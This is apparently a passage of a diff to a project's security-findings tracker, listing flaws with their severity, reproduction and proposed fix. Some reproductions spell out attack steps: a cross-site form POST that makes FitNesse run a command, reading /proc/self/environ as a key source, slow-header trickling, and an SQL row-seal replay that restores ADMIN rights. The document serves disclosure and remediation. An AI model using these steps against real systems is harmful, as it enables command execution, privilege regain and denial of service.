-- Severity: Medium; CONFIRMED (PoC `.f4/fit-csrf.sh` against FitNesse started as eds.sh does: the server side, as a browser with cached Basic credentials sends it)
-- Status: Accepted (small groups: developer tooling only). parked fix 5c81a19e (a guard of the login refuses what asks for it when the browser says it comes from another site); there before the parked streams, and RUNNING.md:1648 names the COMMAND_PATTERN but not that a form in the browser can send it
-- Scope: Ops
-- Relevance: Accept: FitNesse, developer tooling only; needs a developer who is logged in to FitNesse in the browser and visits a hostile page
-- Where: eds.sh:1116 (`-lh -o -a`, Basic login); eds-testing/plugins.properties (`saveData` and `test` stay on, by design)
-- Reproduction: With FitNesse started as eds.sh does and the login cached in the browser: `POST /AnyPageTest?responder=saveData` (form, foreign `Origin`) with `!define COMMAND_PATTERN {touch /tmp/proof}` and a slim table, then `GET /AnyPageTest?responder=test`: the command runs as the developer. FitNesse checks neither Origin, Referer nor a token.
-- To close it: Say plainly in RUNNING.md and in the start message that a page in that browser can run commands as you, and open FitNesse in a separate profile or a private window; better, refuse POSTs and test/suite GETs whose Origin or Referer is not FitNesse's own (the parked guard), or a per-start random path prefix. Related: R2-OPS-2, OPS3-2, OPS4-5.
-
-### OPS4-7: The scripts strip every blank from an operator-chosen claim code; the stone trims only, so a code with an inner space can't be claimed with masterkey load
-
-- Severity: Info; SUSPECTED
-- Status: Accepted (small groups: operations, parked). round-4 fix only on iteration/round-2 (a482c823)
-- Scope: Ops
-- Relevance: Accept: scripts and an operator-chosen claim code; operations not yet discussed
-- Where: accessories/podman/stone:1685; eds.sh:1247; ClaimCode.java:253
-- Reproduction: EDS_CLAIM_CODE='four random words here 2026' and stone masterkey load on a new stone: 401.
-- To close it: Strip only leading/trailing blanks in the scripts, or ignore blanks in the stone
-- Fix reviewed on iteration/round-2: a482c823, c4a0a635, d6e6f09e (F2 review: closed; edge cases F2-8 fixed by d6e6f09e)
-
-### OPS4-10: The image build can't work offline: --no-cache and apk upgrade --no-cache need the Alpine mirrors, and nothing says so
-
-- Severity: Info; CONFIRMED
-- Status: Accepted (small groups: build tooling, parked). round-4 change only on iteration/round-2 (770ae229)
-- Scope: Ops
-- Relevance: Accept: offline image build; operations not yet discussed
-- Where: eds.sh:311; accessories/podman/Containerfile:35
-- Reproduction: Build the first Containerfile steps with --pull=newer --no-cache --network=none: apk exits 99 on unavailable repositories.
-- To close it: Document it and offer an --offline build
-- Fix reviewed on iteration/round-2: 770ae229 (F4 review: read only)
-
-### OPS4-11: The CVE suppressions of .grype.yaml no longer match anything, so they can't be told from live ones
-
-- Severity: Info; CONFIRMED
-- Status: Accepted (small groups: build tooling only). round-4 fix only on iteration/round-2 (770ae229)
-- Scope: Ops
-- Relevance: Accept: CVE scan configuration, tooling only
-- Where: .grype.yaml
-- Reproduction: Syft + Grype on the current image: OpenSSL is 3.5.10-r0, ignoredMatches empty.
-- To close it: Remove them, or fail the scan on unused ignore entries
-- Fix reviewed on iteration/round-2: 770ae229 (F4 review: held, by reading)
-
-### BLACKBOX4-3: The claim accepts file:///proc/self/environ as the MasterKey source: the key is the stone's environment
-
-- Severity: Low; CONFIRMED; caused by 69da6e0b (miss)
-- Status: Accepted (small groups: only the operator with the claim code names the source). code at feature/refactor: MasterKeyFileMode has no pseudo file system refusal
-- Scope: Backend
-- Relevance: Accept: only the claimer with the claim code (the operator) names the source
-- Where: eds-core/.../jce/MasterKeyFileMode.java:61-113; MasterKeyManager claim path
-- Reproduction: On a fresh stone POST /api/v1/masterKey with claimCode and url file:///proc/self/environ: 200 MasterKey unlocked.
-- To close it: Refuse request-named sources on /proc, /sys, /dev (real path, file store type) and KEY=VALUE text
-- Owner decision: pseudo-filesystem refusals also for the starting source? (the owner backlog)
-- Fix reviewed on iteration/round-2: 42796025, 03e009c1 (F3 review: held; /dev/shm F3-7 fixed by 03e009c1)
-
-### BLACKBOX4-9: Request headers have no deadline: a trickled header keeps a connection for ever
-
-- Severity: Low; CONFIRMED
-- Status: Accepted (small groups: sustained outside attacker, temporary; no header deadline in Vert.x). documented limit in SECURITY.md "Slow and idle connections" (header time limit not decided); nginx template at feature/refactor has no client_header_timeout
-- Scope: Backend
-- Relevance: Accept: needs a sustained outside attacker, temporary; Vert.x has no header deadline; a documented known limit
-- Where: HTTP layer settings (EDS_HTTP_IDLE_TIMEOUT); eds-quarkus/.../BodyReceiver.java
-- Reproduction: Send "GET /api/v1/version HTTP/1.1, Host, X-a: " then one header byte every 2 s: still open after 40 s.
-- To close it: A deadline for the request line and headers (e.g. 10 s) and a cap of connections per source
-- Owner decision: header read deadline not possible with current Vert.x, mitigated in proxy templates (the owner backlog)
-- Fix reviewed on iteration/round-2: 78d4315d (client_header_timeout in the template; F1 review: closed only by the proxy)
-
-### TOPIC1-2: A missing target answers differently on update than on add, copy and move, and differently from a non-folder target
-
-- Severity: Info; CONFIRMED; caused by 96ff101f
-- Status: Accepted (the missing-folder answer of updateData stays: unifying it would turn a 409 into a 404, a contract change after the model freeze; owner question open, the default stands)
-- Scope: Backend
-- Relevance: Accept: limit; a contract change after the freeze
-- Where: eds-core/.../managers/ProcessDataManager.java:555-562 (checkFolder) vs :437-441 (findParent)
-- Reproduction: updateData with a random folderId answers 409 'No existing Folder could be found.'; addData under the same id answers 404 'is not a folder'.
-- To close it: let checkFolder answer null and non-folder with findParent's IDENTIFICATION_WARNING, or document both; one answer for 'not a usable folder' across ADD/UPDATE/COPY/MOVE
-
-### TOPIC1-4 / R6-DATA-5: The other parts of DATA4-4's suggested fix are not in this change (existing bad rows, 23503 answered as retry)
-
-- Severity: Info; SUSPECTED
-- Status: Accepted. the owner backlog 'From topic 1': accepted residue, rows moved under a non-folder before the fix stay hidden, no one-off repair (2.0 not live); ConflictFailures still maps 23503 to retry
-- Scope: Backend
-- Relevance: Accept: 2.0 is not live, no old rows to repair
-- Where: eds-core/.../services/ConflictFailures.java:44; no sanity check for rows under a non-folder
-- Reproduction: On a database with a row moved under a non-folder before 96ff101f, deleting that row's parent is answered 503 'try again shortly' for ever.
-- To close it: decide a one-off check/repair before go-live, or record the residue as accepted
-- Re-found in round 6 (R6-DATA-5): `ConflictFailures` answers any 23505 / 23503 as busy (deliberate); the new part is cosmetic: `ProcessDataManager.java :266, :525-527` says "Folder ... not empty" for a file whose thumbnail raced
-
-### T2-1: Tolk sends the passphrase in clear through the proxy of the environment to a plain-http stone that is not on loopback
-
-- Severity: Low; CONFIRMED
-- Status: Partly (reduced, not fixed; owner, 2026-12-07): the warning names the environment's proxy (host only) at register, `update --url` and `accept`, and once per `tolk login`, to stderr; the agent keeps the environment of the `tolk login` which started it (a later NO_PROXY does not reach a running agent); NO_PROXY is documented in TOLK.md. The first passphrase of a register has already crossed the proxy when the warning is read. Before: Open. code at feature/refactor: client.go http.Client without Transport (DefaultTransport uses ProxyFromEnvironment), ws.go:205 http.ProxyFromEnvironment also for ws://; also listed as a new finding of this phase
-- Scope: Tolk
-- Relevance: Owner decision: question: no proxy for plain-http stones, or leave as documented? Now: the environment's proxy is used
-- Where: eds-cli/internal/client/client.go:66-69; eds-cli/internal/ws/ws.go:202-250
-- Reproduction: With HTTP_PROXY set, tolk login to a stone at http://<LAN address> (--insecure-http): the proxy receives POST .../members/login with the Base64 passphrase; loopback is left out.
-- To close it: no proxy for http:// and ws:// stones (Transport.Proxy nil unless https, same in ws.dial), or at least name the proxy in the plain-http warning and document NO_PROXY
-- Owner decision: answered 2026-12-07: name the proxy in the warning and document NO_PROXY; not 'no proxy for plain http'. The transport still uses the environment's proxy.
-
-### T2-2: ScriptsProxyTest checks four fixed files and narrow URL forms, and does not check the value of --noproxy
-
-- Severity: Low; CONFIRMED; caused by 534ff66c
-- Status: Partly (53e543f0); rest: see details. code at feature/refactor: every curl command is a candidate and needs curl -q --noproxy '*' first (value checked; guide code blocks only); still a fixed FILES list of 4, an assumeTrue skip without eds.sh, and one compliant curl on a joined line hides a second; rest carried by no other id
-- Scope: Ops
-- Relevance: Accept: left: fixed file list and joined curl lines; a test of scripts, tooling only
-- Where: eds-core/src/test/.../ScriptsProxyTest.java:44-64
-- Reproduction: A new script outside the four files with curl to localhost, or "curl -q --noproxy '*' url1; curl -s http://localhost/..." on one line, keeps the test green.
-- To close it: scan all scripts/docs by glob, check each curl invocation on its own, fail instead of skipping in a full checkout
-
-### T3-1: A Session whose lookup checksum was made with the old MasterKey but whose crypto was sealed with the new one is not ended
-
-- Severity: Low; CONFIRMED; caused by 43783696
-- Status: Accepted. bad81ed0 pins it in MasterKeyRotationTest and PLAN.md records 'Decided: no code for it' (no old-key ciphertext, unreachable, removed at expiry); RUNNING.md/SECURITY.md say so; retire still checks crypto only
-- Scope: Backend
-- Relevance: Accept: decided in PLAN.md: no old-key ciphertext, removed at expiry
-- Where: eds-core/.../model/CommonDao.java:1028 (removeSessionsNotSealedWith); managers/ProcessMemberManager.java:488,496
-- Reproduction: A stone with version 2 loaded and its newer delay passed but not yet switched: a login writes checksum HMAC_v1 and crypto sealed v2; after the retirement the row stays and its token is never found.
-- To close it: version the checksum (or derive the HMAC key from writeVersion) and delete in retire where either is old; at least correct PLAN/SECURITY
-
-### TOPIC6-3: 'readable only by its user' does not give the mode or the owner the container needs
-
-- Severity: Low; CONFIRMED (mode 0644) / SUSPECTED (other owner); caused by fa5e8549
-- Status: Partly (aa4c4c1d); rest: NEW-10. code at feature/refactor: help and RUNNING say 'owned by the user of the stone it is given to, with mode 600'; stone check (stone:1188-1193) still tests size and mode only, not the owner: rest is NEW-10
-- Scope: Ops
-- Relevance: Accept: left: NEW-10; operations not yet discussed
-- Where: accessories/podman/stone:604,1339-1340; RUNNING.md:272-274; MasterKeyManager.java:269-281
-- Reproduction: A root-owned 0600 copy (sudo cp) of masterkey.next is unreadable in the keep-id container: the stone logs 'could not be read' and locks at the take-over; stone check sees nothing.
-- To close it: write owner and mode 600 in help and RUNNING; optionally stone check flags a file not owned by $(id -u)
-
-### TOPIC6-6 / R6-CRYPTO-6: Nothing tells the operator early that a stone has a different next source
-
-- Severity: Info; CONFIRMED
-- Status: Accepted (small groups: several stones on one database, operations, parked). code at feature/refactor: refreshVersions calls loadWith(row, next) and ignores the result, the status has no next-source value, stone check prints no fingerprint; also listed as a new finding of this phase
-- Scope: Ops
-- Relevance: Accept: several stones on one database during a MasterKey replacement; operations not yet discussed (the server ERROR in refreshVersions would be Backend)
-- Where: accessories/podman/stone:1175-1181 (stone check); MasterKeyManager.java:365-370 (refreshVersions); StatusManager.java:286-287
-- Reproduction: Give stone B another masterkey.next than A and rotate on A: B logs nothing and answers 'loads it: try again' until it locks itself at the take-over.
-- To close it: fingerprint of masterkey.next in stone check/generate --next to compare; ERROR in refreshVersions when the NEXT row doesn't match; a status value masterKeyNextLoaded
-- Fix reviewed on iteration/round-2: 547a3dba (stone check and 'masterkey fingerprint --next' print a fingerprint to compare; F4 review: fingerprint sound; no server ERROR)
-- Re-found in round 6 (R6-CRYPTO-6): the same flaw: the take-over does not check that every live stone has the new version (the triage also names OPS4-3)
-
-### NEW-5: The stone script's apiUrl with an IPv6 bind address builds an invalid URL (no brackets)
-
-- Severity: Low; CONFIRMED
-- Status: Accepted (small groups: operations, parked). code at feature/refactor: apiUrl echoes http://$(localAddress):$(port)/api/v1 and localAddress maps only 0.0.0.0 and empty; '::1' gives http://::1:8080 and '::' is not mapped to loopback; read only, severity judged here, not by a report
-- Scope: Ops
-- Relevance: Accept: stone script with an IPv6 bind address; operations not yet discussed
-- Where: accessories/podman/stone:150-164 (bindAddress, localAddress, apiUrl)
-- Reproduction: STONE_BIND=::1, then stone masterkey load: curl is given http://::1:8080/api/v1/masterKey, which is not a valid URL.
-- To close it: bracket IPv6 literals in apiUrl, and map '::' to a loopback address in localAddress
-
-### NEW-6 / R5-CRYPTO-7 / R6-CRYPTO-3 / R8-CRYPTO-3: An invitation issued behind the flip on a stone that has not switched keeps an old-version HMAC salt: the invitee can't join and the name is blocked for 7 days
-
-- Severity: Low; CONFIRMED
-- Status: Accepted (small groups: several stones on one database during a MasterKey replacement; nothing lost). code at feature/refactor: retire only deletes Sessions (removeSessionsNotSealedWith); pending invitations are ended at the flip only; severity from the topic 3 review (Low)
-- Scope: Backend
-- Relevance: Accept: needs several stones on one database during a MasterKey replacement; nothing lost, a new invitation after expiry
-- Where: eds-core/.../managers/ProcessMemberManager.java:329; MasterKeyRotationManager.java:404-420 (retire)
-- Reproduction: After the flip, on a stone still at version 1, invite a new name; after the switch the acceptance answers 'The given invitation is invalid.' and a new invitation is refused until the old one expires.
-- To close it: at the retirement also end pending invitations made behind the flip (version the salt), or repeat the flip's end of invitations
-- Re-found in round 5 (R5-CRYPTO-7; reviewer: the MasterKey replacement work, so a miss of it, here already known as NEW-6): the same window, SUSPECTED from `MasterKeyRotationManager.flip/retire`, `anewMember` and `ProcessMemberManager.invitedAccount:335`, `invitationMatches:1003`; the reviewer's fix: `retire` also ends pending invitations created after the flip time, or accept both HMAC versions while two are loaded. RUNNING.md describes the same window for Sessions but not for invitations.
-- Re-found in round 6 (R6-CRYPTO-3): the same flaw (`ProcessMemberManager :335`, `:1003`); the reviewer's fix is in the row: end the invitations again at `retire`
-- Re-found in round 8 (R8-CRYPTO-3; SUSPECTED, by reading): the token of an invitation is kept as `HMAC(hmacKey of the version current on the writing stone, token)` (`ProcessMemberManager.invitedAccount` :336); `MasterKeyRotationManager.flip` ends the invitations pending at the flip only, and `retire` ends the Sessions which are not of the current version but nothing for invitations; after the retirement the invitee gets 'invalid invitation' until the invitation expires and the name can't be invited again meanwhile. Fix named: in `retire` end the pending invitations (compare `altered` or `added` with the flip time), or let `invitationMatches` also try the previous version's HMAC key while a version is loaded. The status stays Accepted.
-
-### NEW-7: Values sealed by request paths behind the flip are covered only up to the retire commit: one which commits >90 s after the flip stays unreadable
-
-- Severity: Low; SUSPECTED
-- Status: Accepted (owner, 2026-12-07): a request must run over 90 s across a flip; a written limit. Before: Open. code at feature/refactor: retire checks stale(current) once in its transaction, nothing refuses or reseals a later old-version write; the topic 3 review found no request path that seals these and commits that late; severity judged here, not by a report
-- Scope: Backend
-- Relevance: Accept (owner, 2026-12-07; was Fix if cheap). Earlier: Fix if cheap: no request path is known that commits >90 s after the flip; check stale again after the retirement (or refuse a retired version at flush); becomes Blocks if such a path is found
-- Where: MasterKeyRotationManager.java:404-420 (retire); members salt/private_key/recovery_key, trustee/invitation circle_key, row seals
-- Reproduction: A request transaction which sealed a Trustee circle_key with version 1 before its stone switched, and commits after the retirement, leaves a row the stone can't read.
-- To close it: refuse at flush a seal with a retired version, or check stale again after the retirement
-
-### NEW-10: stone check does not test the owner of masterkey.next: a copy owned by another user is unreadable in the container and the stone runs without a next source
-
-- Severity: Low; SUSPECTED
-- Status: Accepted (small groups: operations, parked). code at feature/refactor: stone check tests [[ -s ]] and find -perm /077 only, no owner test; severity judged here, not by a report (TOPIC6-3's Low)
-- Scope: Ops
-- Relevance: Accept: stone check of the file owner; operations not yet discussed
-- Where: accessories/podman/stone:1188-1193 (check); eds-core/.../managers/MasterKeyManager.java:269-281
-- Reproduction: sudo cp a 0600 next file into the instance home and stone restart: the log says 'The source of the next MasterKey could not be read', stone check reports it OK, the stone locks at the take-over.
-- To close it: stone check flags a masterkey.next not owned by $(id -u), with the chown to-do
-
-### TOPIC9-1: A Member deletion at the same moment as a Circle deletion can answer DATABASE_ERROR
-
-- Severity: Low; CONFIRMED by reading (found while fixing the flaky RotationLockOrderPostgresTest, topic 9)
-- Status: Accepted (small groups: rolled back, nothing damaged)
-- Scope: Backend
-- Relevance: Accept: needs a Member deletion and a Circle deletion in the same moment; the answer is a refusal after a rollback, nothing is damaged
-- Where: CommonDao.findList (turns the failed eager load into DATABASE_ERROR); ProcessMemberManager (delete of a Member)
-- To close it: pass over a Circle which is gone between the trustee query and its load (answer busy and let the caller retry)
-
-### R5-AUTHZ-4 / R6-AUTHZ-3 / R8-DATA-3: A pending invitation into a Circle is deleted silently when the Circle Secret rotates; the invitee's acceptance succeeds without the Circle
-
-- Severity: Low; CONFIRMED; long-standing
+- Severity: Low
 - Status: Open; parked: owner question
-- Scope: Backend
-- Relevance: Owner decision: question: accept as a documented limit (recommended), or approve a schema addition so the invitee or the inviter can be told? (a notice needs persistent state: a schema change after the freeze)
+- Relevance: Owner decision
 - Where: RotationManager (start of a rotation, log "N pending invitations into it were deleted"); ProcessMemberManager.processInvitation (~:700, `grant.getKey().getStatus() != ACTIVE` -> delete)
 - Reproduction: PoC authz/t16.py: alice invites `latecomer` into Fam, then rotateCircle; latecomer accepts: 200 "successfully processed", recovery code issued, login works, `fetchCircles` is empty.
 - To close it: Tell the acceptor in the answer that the access to the Circle ended with a rotation and to ask the administrator again, and mark the invited account for the inviter (the token is not known at the rotation, so the grants cannot be re-wrapped).
-- Re-found in round 6 (R6-AUTHZ-3): the same flaw (the reviewer rated it Medium; the row keeps Low: no access widening, a lost room, the administrator can add again)
-- Re-found in round 8 (R8-DATA-3; PoC `data/t12.py`: 24 invitations accepted in parallel with `PUT /circles/{id}/rotation`): 22 of 24 fine; 2 answered 200 'processed' with no Circle (facets 1 and 2 of this row); **facet 3, new**: 1 of 24 got a Trustee row on the key which the rotation had just retired, with no previous key; reading the object (already on the new key) answered HTTP 500 with returnCode 591 'The Circle Secret of the object is not available.'; a later read answered 200 after the rotation's `end` moved the Trustee (it heals). Compared with the round-1 tree: `processInvitation` had the same grant loop and no Circle lock then, so long-standing; the first-choice change did not touch the path (the new account has no Trustee rows when it chooses). Fix named: `lockCircle` in `processInvitation` after the Member row (the order Member then Circle holds), refuse as 'the invitation went with the rotation' when the grant is gone, and map 'secret not available' during a rotation to 503.
 
-### R5-CRYPTO-1: Row seals have no freshness: an old sealed row put back with SQL is accepted (a removed or demoted Member regains access, also to data written after the removal)
+#### R5-CRYPTO-6: A sealed value or seal of a MasterKey version which the database names but the stone lacks locks the whole stone, and a database writer can trigger it
 
-- Severity: Medium; CONFIRMED; long-standing (the row-seal design)
-- Status: Accepted (owner, 2026-12-07): accept the replay limit, documented in SECURITY.md, RUNNING.md and the RowSeal Javadoc. Before: Open. round 5, crypto reviewer. SECURITY.md ("What a database writer can still do", "Accepted limits") already lists the replay of an older valid row, deletion and the restore of an older database as limits; what it does not say is below
-- Scope: Backend
-- Relevance: Owner decision: question: accept the documented limit, or add freshness (an epoch row sealed with the MasterKey and bumped with each authority change, or a manifest with a version per row, the same mechanism as TOPIC8-1)? A change of the covered rows is a schema and model change: decide before go-live. Recommendation: accept for 2.0, and write the whole limit down (RUNNING.md, the RowSeal Javadoc, and in SECURITY.md that a resurrected row of a removed Member is not inert: the rotation set by the removal wraps the new Circle Secret for it) (proposal of 2026-12-03; the owner may overrule)
-- Where: eds-core/.../jce/RowSeal.java:58-260 (input is table, own id and columns, nothing that changes per write); model/entities/Sealed.java, RowSealListener.java:62-72 (a pure MAC check on load); RUNNING.md "Sealed rows and repairs" ("A row which someone changed with SQL ... fails its check")
-- Reproduction: PoC crypto/t6.py: Alice is ADMIN trustee, row snapshot (`trust_level`, `row_mac`), demoted to READ (403), then `update eds_trustees set trust_level='ADMIN', row_mac='<old>'`: addData and alterTrustee as ADMIN answer 200. crypto/t7.py: carol's `eds_members` and `eds_trustees` rows copied, carol deleted, copies inserted again: she logs in, reads and writes; the rotation set by her removal then wrapped the NEW Circle Secret for the resurrected row. Settings, Circle, feature and entry rows behave the same; the stored content (checksum is an unkeyed hash) could be rolled back too (read, not run).
-- To close it: At least state the limit in RUNNING.md and the RowSeal Javadoc (Docs, cheap). To close it: a keyed freshness the SQL writer cannot forge (an `eds_seal_epoch` row sealed with the MasterKey, bumped in the transaction of each authority change; or a Merkle-like manifest as for the settings names).
-- Owner decision: Accept the replay limit as documented, or freshness before go-live? Recommendation: accept, document fully.
-
-### R5-CRYPTO-6: A sealed value or seal of a MasterKey version which the database names but the stone lacks locks the whole stone, and a database writer can trigger it
-
-- Severity: Low; SUSPECTED (read); caused by 4886af52 (miss: the lock of a stored newer version is the designed answer of that fix)
-- Status: Open. round 5, crypto reviewer. R2-CRYPTO-7 / R2-DATA-11 (Fixed) closed the client-supplied and peers values; the stored case locks on purpose
-- Scope: Backend
-- Relevance: Accept: needs a database writer, who can stop the stone in simpler ways; the lock on a stored value of a newer version is the designed reaction to a stone started without the new source; it lasts until a restart with the right sources (proposal of 2026-12-03; the owner may overrule)
+- Severity: Low
+- Status: Open
+- Relevance: Accept
 - Where: jce/MasterKey.java:805-838 (`lacksNewer`/`unavailable`: a stored value of a known newer version with no next secret in memory calls `keys().set(null)`); RowSeal.verify (:247-260, a seal "1.3.x"); MasterKeyManager.refreshVersions
 - Reproduction: Would be confirmed by inserting an `eds_masterkey` row of version 3 in state NEXT and putting `AQAD...` into a Member's `salt`, then logging in. Also a restore of a database taken in the middle of a replacement into a stone which lacks the next source.
 - To close it: Accept, or lock only after the same bad version is seen in rows of several tables; log once.
 
-### R5-HTTP-7 / R5-FEAT-7 / R6-HTTP-13 / R8-HTTP-6: Answers of the HTTP and REST layer which carry no EDS body or the wrong shape: 400, 404, 405, 414, 415 and 431 with an empty body, a malformed numeric query parameter answers a bare 404, and the HTML 404 of `/api/v1/%2e%2e/x` has no API headers
+#### R5-HTTP-9: The default minimum pace of 32 KiB/s ends downloads and uploads of clients on slow links, and the message does not say which setting to change
 
-- Severity: Low; CONFIRMED; long-standing (BodyLimit and BodyReceiver answers by 47019591 and earlier)
-- Status: Accepted (documented: 9981f470; answers of the HTTP layer without an EDS body are named in the overview)
-- Scope: Backend
-- Relevance: Accept: documented; the HTTP layer answers before EDS is reached
-- Where: BodyLimit.refuse (411 with `returnCode` 406), BodyReceiver (408 with 406), CommonService.runRequest (always HTTP 200), FailureMapper Javadoc ("every endpoint answers with the EDS answer"); CircleFeatureService.getEntries (`after`, `before`, `limit` as Long/Integer), getEntryCount (`after`), StatusService.getStatus (`since`)
-- Reproduction: PoC http/ (chunked POST: 411 with returnCode 406; malformed JSON, `[1]`, a bad Base64 or enum: 400 with an empty body; unknown path 404, wrong method 405, media type 415, 414, 431: empty; `/api/v1/%2e%2e/x`: the HTTP layer's HTML page without the API headers). PoC features/ (`GET .../entries?limit=abc`, `?after=abc`, `.../count?after=abc`, `/status?since=abc`: 404 with an empty body).
-- To close it: Take the four parameters as String and parse them in the manager (406), or add an exception mapper for the JAX-RS conversion failure; one failure handler which renders an EDS body for 400/404/405/414/415/431, and the API headers on every `/api` path before routing; document the three shapes.
-- Re-found in round 6 (R6-HTTP-13): the same; add-on: the framework text of an HTTP-layer error tells the stack version
-- Re-found in round 8 (R8-HTTP-6; PoC `http/probes.py`): malformed JSON answers 400 with `content-length: 0`, a wrong Content-Type 415, an unknown path 404 with no body, and 431, 414, 400 of the HTTP layer have no EDS body (the row's list). New facet (CORS): for a Rune on another origin which is in `eds.cors.value`, the refusals made by the filters which run before JAX-RS (413 and 411 of `BodyLimit`, 408 and 503 of `BodyReceiver`) carry no `Access-Control-Allow-Origin` (`OriginFilter` is a JAX-RS filter), so the browser reports a network failure instead of letting the client read `SERVICE_BUSY`; the facet was widened by 996f91e0 (the 408 and 503 of `BodyReceiver` are new). Fix named: a small `ExceptionMapper` or Vert.x failure handler for the 4xx of the HTTP layer with the EDS body, and the CORS headers in a Vert.x filter (as `ApiHeaders`) instead of the JAX-RS filter.
-- Correction of the CORS facet from the review of 2026-12-05 and 2026-12-06 (REVIEW.md F-NEW-3, R4-7; read, not run): the refusals 413 and 411 of `BodyLimit` (Vert.x layer) do lack the CORS headers, but 408 and 503 of `BodyReceiver` go through the global abort chain and do get them on Quarkus 3.40.1.1; the first sentence of the facet is therefore half wrong for `BodyReceiver`. Open: one `curl` with an `Origin:` header against a 408 before the row text is changed.
-
-### R5-HTTP-9: The default minimum pace of 32 KiB/s ends downloads and uploads of clients on slow links, and the message does not say which setting to change
-
-- Severity: Low; SUSPECTED for real links (the cut itself CONFIRMED); caused by 974b6000, 3e24b752 (miss: the effect on slow links was an owner question, the missing hint in the message was not seen)
-- Status: Open. round 5, http reviewer Owner decision Q14 (2026-12-06): keep the pace floor at 32 KiB/s; only a hint of the setting in the 408 text is wanted (this row, still Open).
-- Scope: Backend
-- Relevance: Owner decision: question: the default pace for downloads and uploads (the owner list already asks "settings or constants?"). Recommendation: name the setting in the 408 text and in the message of a cut upload now (cheap, no policy), keep 32 KiB/s until the topic 'Simple source-independent limits' decides the defaults (proposal of 2026-12-03; the owner may overrule)
+- Severity: Low
+- Status: Open
+- Relevance: Owner decision
 - Where: Settings `eds.stream.min.bytes.per.second` (32768), `eds.stream.write.timeout.seconds` (60, also the grace), RateFloor, BodyReceiver (10 s grace for every JSON body)
 - Reproduction: PoC http/: a 1 KiB/s reader is cut after about 50 s. A JSON body (login, addData with inline data up to 10 MiB) must keep 32 KiB/s after 10 s, so an inline upload of 10 MiB from a link under 256 kbit/s fails with 408.
 - To close it: Name the setting in the 408 text and in the client-visible message of a cut upload; consider a default of 8 KiB/s.
 - Owner decision: Default pace floor for slow links (R5-HTTP-9); recommendation: name the setting in the message now, decide the number with the limits topic.
-- Facet from the round 9 review (REVIEW.md F-NEW-2): the 130 second cap of the large class is shorter than the pace floor needs for the largest legal bodies: 16 MiB at 32 KiB/s needs 512 seconds, the cap ends it after about 4 MiB (408). Known and written in SECURITY.md and RUNNING.md (inline content over about 105 KiB/s goes with `PUT …/content`, which has no total time); `setSecrets` and entries of the large class have no such way. Owner decision of 2026-12-05: the pace stays at 32 KiB/s as a setting. A cap of max(130 s, limit / pace + grace) is the alternative, which would give back what the cap took from the pool.
 
-### R5-HTTP-11 / R6-HTTP-6 / R7-HTTP-1 / R7-FEAT-3 / R8-HTTP-4: The WebSocket accepts any `Origin`, has no limit of connections per Member after AUTH, and its read frames (GET, LIST, COUNT, JOIN) are not budgeted
+#### R5-HTTP-11 / R6-HTTP-6 / R7-HTTP-1 / R7-FEAT-3 / R8-HTTP-4: The WebSocket accepts any `Origin`, has no limit of connections per Member after AUTH, and its read frames (GET, LIST, COUNT, JOIN) are not budgeted
 
-- Severity: Low; SUSPECTED (read), the Origin acceptance CONFIRMED (`Origin: https://evil.example` gets 101)
-- Status: Open. round 5, http reviewer
-- Scope: Backend
-- Relevance: Accept: needs a Member with a valid session (the AUTH frame is the only credential, so cross-site hijacking has nothing to ride on); a per-Member connection cap and a token bucket for read frames are hardening which could join the topic 'Simple source-independent limits'; compare R5-FEAT-6 (proposal of 2026-12-03; the owner may overrule)
+- Severity: Low
+- Status: Open
+- Relevance: Accept
 - Where: SocketEndpoint (no origin check); SocketHub.spend (only ADD, CHANGE, REMOVE, CLOSE); SocketWorkProducer (frames run on the shared Quarkus worker pool); SessionConnection
 - Reproduction: Would be confirmed by 100 connections of one session each sending LIST frames in a loop and measuring the latency of `/circles` (not run).
 - To close it: A per-Member connection limit and a token bucket for read frames; check `Origin` against the CORS setting plus the stone's own host.
-- Re-found in round 6 (R6-HTTP-6): the same: no cap per Member after AUTH, budgets per connection, reads unbudgeted (the signals are R5-FEAT-6)
-- Re-found in round 7 (R7-HTTP-1, R7-FEAT-3, PoC): 100 connections sent 51,820 JOIN frames in 8 s with no refusal and a latency 2 to 3 times higher, no failure; the signal budget is per connection, not per Member.
-- Re-found in round 8 (R8-HTTP-4; PoC): one token authenticated and joined a Circle on 2000 connections in a few seconds (`READY` and `JOINED` each): 2046 descriptors and 96 threads in the stone, +18 MB heap (about 9 KB a connection), the stone stayed responsive; every event of the Circle is fanned out to all of them (`announce`), and each connection may queue up to 32 MiB characters (`MAX_PENDING_SENT`) before it is closed. A container default `nofile` of 1024 is reached at about 1000 connections. Fix named: a cap of about 20 open authenticated connections per Member and per Session, the next refused with 1013, counted where the pre-AUTH place is released.
+- 2026-12-10: the connections per Member are R9-HTTP-5; the reviewer found the missing Origin check sound (the token comes in the AUTH frame, no cookies)
 
-### R5-DATA-3 / R5-DATA-4 / R6-DATA-6 / R8-HTTP-5: A stalled upload still holds its place, its row locks and a connection; the pool budget is not counted
+#### R5-FEAT-6 / R6-FEAT-6: Signal frames have no frame-rate limit: an empty signal is free, and each signal is authenticated against the database before the interval is looked at
 
-- Severity: Medium; CONFIRMED; long-standing (the upload's early lock is part of the lock-order work of d106c886 and later, the missing timeout is old)
-- Status: Accepted (owner, 2026-12-07): the remaining bound is accepted, an upload which stalls is held, with its place, row locks and connection, until the 60 s read timeout of the HTTP layer ends it (`PacedInput.counted` checks the pace floor only after a read returns; R8-HTTP-5), written in `SECURITY.md` "Places of the writes" and `RUNNING.md` "Writes and locks"; R6-DATA-6 (the pool budget) is covered by the pool reserve (reasoned, not measured). A starved pool or a lock timeout inside a read answered with an error of the stone, not 503, is fixed on 2026-12-08: a starved pool, a lock timeout and a conflict inside a read are answered `SERVICE_BUSY` (the text is `ConflictFailures.STARVED`; the Agroal text it recognises is pinned by a test on a real pool), and the stream place for a large copy or move is closed as covered (owner default, 2026-12-08: a large copy and a large move are counted writes which take two write places, pinned by `ShareBeanLargeDataTest`; the copies of the rotation job take none, accepted background work). What the next paragraph says about the gate (the 15 minute run with 16 users and a matched pool) for the cap which follows the pool still holds. Before: Partly (write limit, lock timeout); the limit "a few Members can fill the stone's write room" is Accepted (owner, 2026-12-06 for the fixed 8; 2026-12-07 for the room which follows the pool, and for the pile-up of writes plus open streams which can briefly exceed the pool; `SECURITY.md` "Places of the writes", `RUNNING.md` "Writes and locks"), the rest of the row stays as it is. round 5, data reviewer. **The cap of the stone (2026-12-07):** the fixed 8 of 073690e6 was too low for the stress load: the 1 hour load test (16 users, 6 rooms, pool 30) had 201,266 FAILED of 10.6 M requests (the writes beyond the 8 were answered 503 and the test does not repeat), while 15 minute runs without the count, or with only the stone's number lifted, were clean; the peak of writes in flight at 16 users is 17 (a counter in a 15 minute run with the 